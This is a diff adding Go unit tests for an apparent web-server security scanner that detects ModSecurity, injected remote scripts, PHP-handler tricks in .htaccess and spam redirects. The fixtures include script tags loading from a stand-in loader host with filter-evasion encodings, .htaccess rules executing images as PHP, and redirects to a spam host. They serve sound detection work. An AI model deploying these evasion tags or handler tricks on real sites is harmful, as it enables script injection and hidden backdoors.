@@ -205,10 +205,13 @@ func TestModsecSwitchIsNotAPath(t *testing.T) {
 		"apache tab":             {platform.WSApache, "SecRuleEngine\tOn", true},
 		"apache after long line": {platform.WSApache, "# " + strings.Repeat("x", 70<<10) + "\nSecRuleEngine On", true},
 		"nginx after long line":  {platform.WSNginx, "# " + strings.Repeat("x", 70<<10) + "\nmodsecurity on;", true},
+		"litespeed XML comment":  {platform.WSLiteSpeed, "<!-- disabled\n<modsecurity>1</modsecurity>\n-->", false},
+		"litespeed condition":    {platform.WSLiteSpeed, "<IfModule mod_security>", false},
 		"litespeed path":         {platform.WSLiteSpeed, "<fileName>/var/log/mod_security/audit.log</fileName>", false},
 		"litespeed file":         {platform.WSLiteSpeed, "<fileName>modsecurity.conf</fileName>", false},
 		"litespeed comment":      {platform.WSLiteSpeed, "# module mod_security {", false},
 		"litespeed module":       {platform.WSLiteSpeed, "module mod_security {", true},
+		"litespeed enable":       {platform.WSLiteSpeed, "<enableModSecurity>1</enableModSecurity>", true},
 		"litespeed element":      {platform.WSLiteSpeed, "<modsecurity>1</modsecurity>", true},
 	} {
 		if got := modsecEnabledInConfig(platform.Info{WebServer: tc.server}, tc.config); got != tc.want {
@@ -232,5 +235,178 @@ func TestModsecIsDetectedFromItsModuleFile(t *testing.T) {
 		if !modsecDetected(platform.Info{WebServer: platform.WSApache, ApacheConfigDir: dir}, func(err error) {}) {
 			t.Errorf("%s: not detected", file)
 		}
+	}
+}
+
+func TestScriptSourcesInStoredFragments(t *testing.T) {
+	for name, tag := range map[string]string{
+		"cross-scheme without slashes": `<script src="http:loader.example.tk/a.js"></script>`,
+		"cross-scheme with one slash":  `<script src="https:/loader.example.tk/a.js"></script>`,
+		"mixed slashes":                `<script src="https:\/loader.example.tk/a.js"></script>`,
+		"punctuation in user":          `<script src="https://www.google.com'@loader.example.tk/a.js"></script>`,
+		"leading control":              `<script src="&#1;https://loader.example.tk/a.js"></script>`,
+		"after unrelated markup":       `<textarea><script data-x=">" src="https&#58;//loader.example.tk/a.js"></script>`,
+		"adjacent fragment":            `<script data-src=//www.google.com/<script/src=//loader.example.tk/a.js></script>`,
+		"long broken prefix":           strings.Repeat(`<script a="`, 50001) + `<script src="https&#58;//loader.example.tk/a.js"></script>`,
+	} {
+		t.Run(name, func(t *testing.T) {
+			if got := extractMaliciousScriptURL(tag); !strings.Contains(got, "loader.example.tk") || !hasMaliciousExternalScriptInPost(tag) {
+				t.Errorf("missing loader, got %.120q", got)
+			}
+		})
+	}
+}
+
+func TestScriptRemovalUsesCompleteLiteralTags(t *testing.T) {
+	keep := `<script src="https://www.google.com/x"></script>`
+	for _, tag := range []string{
+		`<script data-x="a>b" src="` + loader + `"></script>`,
+		`<script src="https&#58;//loader.example.tk/a.js"></script>`,
+		`<script src=" ` + loader + `"></script>`,
+	} {
+		for _, bad := range []string{tag, "</style>" + tag + "<style>"} {
+			if got := removeMaliciousScripts(keep + bad); got != keep {
+				t.Errorf("got %q, want %q", got, keep)
+			}
+		}
+	}
+	escaped := `<script src='https:\/\/loader.example.tk\/a.js' data-src='https://www.google.com/x'></script>`
+	if got := removeMaliciousScripts(escaped); got != escaped {
+		t.Errorf("rewrote escaped markup: %q", got)
+	}
+}
+
+func TestApacheFilePatternsWithVariableExtensions(t *testing.T) {
+	for _, tc := range []struct {
+		open, file string
+		want       bool
+	}{
+		{`<Files ~ "\.[jg]pg$">`, "a.jpg", true},
+		{`<FilesMatch "\.[jg]pg$">`, "a.jpg", true},
+		{`<Files ~ "\.jpe?g$">`, "a.jpeg", true},
+		{`<Files ~ "\.php">`, "a.php.png", true},
+		{`<Files ~ "\.(jpg|p[nd]g)$">`, "a.png", true},
+		{`<Files ~ "\.jpg$>`, "a.txt", false},
+		{`<Files ~ "\.php$>`, "a.txt", false},
+		{`<Files "a.jpg>`, "a.jpg", true},
+	} {
+		closeTag := "</Files>"
+		if strings.HasPrefix(tc.open, "<FilesMatch") {
+			closeTag = "</FilesMatch>"
+		}
+		body := []byte(tc.open + "\nSetHandler application/x-httpd-php\n" + closeTag + "\n")
+		if got := parsePHPHandlerDirectives(body).executes(tc.file); got != tc.want {
+			t.Errorf("%s on %s: got %t", tc.open, tc.file, got)
+		}
+		findings, _ := auditHtaccessLegacyContent("/home/alice/public_html/.htaccess", body, nil, nil)
+		if want := !strings.Contains(tc.open, `\.php$`); (len(findings) != 0) != want {
+			t.Errorf("%s: findings %v", tc.open, findings)
+		}
+	}
+}
+
+func TestApacheVersionedPHPFiles(t *testing.T) {
+	body := []byte(`<FilesMatch "\.(php[0-9]?|phtml)$">
+    SetHandler application/x-httpd-php
+</FilesMatch>`)
+	overlay := phpHandlerOverlay{}.mergeHtaccess(body)
+	for _, file := range []string{"a.php", "a.php0", "a.php1", "a.php9", "a.phtml"} {
+		if !overlay.executes(file) {
+			t.Errorf("missing %s", file)
+		}
+	}
+	if overlay.executes("a.php99") || overlay.executes("a.png") {
+		t.Error("versioned PHP pattern matched unrelated files")
+	}
+	if findings, _ := auditHtaccessLegacyContent("/home/alice/public_html/.htaccess", body, nil, nil); len(findings) != 0 {
+		t.Errorf("standard PHP handler flagged: %v", findings)
+	}
+}
+
+func TestApacheRedirectQuoting(t *testing.T) {
+	for _, rule := range []string{
+		`RewriteRule ^test$ https://user'foo@spam.example.tk/x [R=302,L]`,
+		`RewriteRule ^test$ "https://user'foo@spam.example.tk/x" [R=302,L]`,
+		`RewriteRule "^test( bar)?$" "https://spam.example.tk" [R=302,L]`,
+	} {
+		if got := detectSpamRedirect([]byte(rule), ""); len(got) != 1 {
+			t.Errorf("missed %s", rule)
+		}
+	}
+	if got := detectErrorDocumentHijack([]byte(`ErrorDocument 404 "https://acmegroup.example'foo@spam.example.tk/x"`), "/home/acmegroup/public_html/.htaccess"); len(got) != 1 {
+		t.Error("missed external error document")
+	}
+}
+
+func TestTitleRequiresCompleteHTMLEndTag(t *testing.T) {
+	for _, body := range []string{"before</title\v>after", "before</title\x85>after"} {
+		if got := extractTitle("<title>" + body + "</title>"); got != body {
+			t.Errorf("got %q, want %q", got, body)
+		}
+	}
+	if got := extractTitle("<title>login</title "); got != "" {
+		t.Errorf("title with truncated end tag: %q", got)
+	}
+}
+
+func TestIndexFormatAcrossVersions(t *testing.T) {
+	path := filepath.Join(t.TempDir(), "index")
+	const ordinary = "/home/alice/a.php"
+	const quoted = `"/home/alice/b.php"`
+	if err := os.WriteFile(path, []byte(ordinary+"\n"+quoted+"\n"), 0600); err != nil {
+		t.Fatal(err)
+	}
+	if got, err := loadIndex(path); err != nil || !slices.Equal(got, []string{ordinary, quoted}) {
+		t.Fatalf("changed legacy entries: %q, err %v", got, err)
+	}
+	if err := writeIndex(path, []string{ordinary, "/home/alice/a\n/home/alice/b.php"}); err != nil {
+		t.Fatal(err)
+	}
+	data, err := os.ReadFile(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// Older readers split only at newlines and group by directory.
+	lines := strings.Split(strings.TrimSuffix(string(data), "\n"), "\n")
+	if len(lines) != 2 || !slices.Equal(groupEntriesByUploadDir(lines)["/home/alice"], []string{ordinary}) {
+		t.Errorf("legacy reader sees %q", lines)
+	}
+}
+
+func TestModsecApacheConfigLayouts(t *testing.T) {
+	withMockCmd(t, &mockCmd{})
+	for _, tc := range []struct {
+		name, file string
+		panel      platform.Panel
+		server     platform.WebServer
+	}{
+		{"RHEL main", "conf/httpd.conf", platform.PanelNone, platform.WSApache},
+		{"cPanel compatibility link", "conf.modules.d/800-mod_security2.conf", platform.PanelCPanel, platform.WSApache},
+		{"cPanel LiteSpeed", "conf.modules.d/800-mod_security2.conf", platform.PanelCPanel, platform.WSLiteSpeed},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			root := t.TempDir()
+			path := filepath.Join(root, tc.file)
+			if err := os.MkdirAll(filepath.Dir(path), 0755); err != nil {
+				t.Fatal(err)
+			}
+			if err := os.WriteFile(path, []byte("LoadModule security2_module modules/mod_security2.so\n"), 0644); err != nil {
+				t.Fatal(err)
+			}
+			info := platform.Info{OS: platform.OSAlma, Panel: tc.panel, WebServer: tc.server, ApacheConfigDir: root}
+			if tc.panel == platform.PanelCPanel && tc.server == platform.WSApache {
+				conf := filepath.Join(root, "conf")
+				if err := os.Mkdir(conf, 0755); err != nil {
+					t.Fatal(err)
+				}
+				info.ApacheConfigDir = filepath.Join(t.TempDir(), "conf")
+				if err := os.Symlink(conf, info.ApacheConfigDir); err != nil {
+					t.Fatal(err)
+				}
+			}
+			if !modsecDetected(info, nil) {
+				t.Error("module not found")
+			}
+		})
 	}
 }
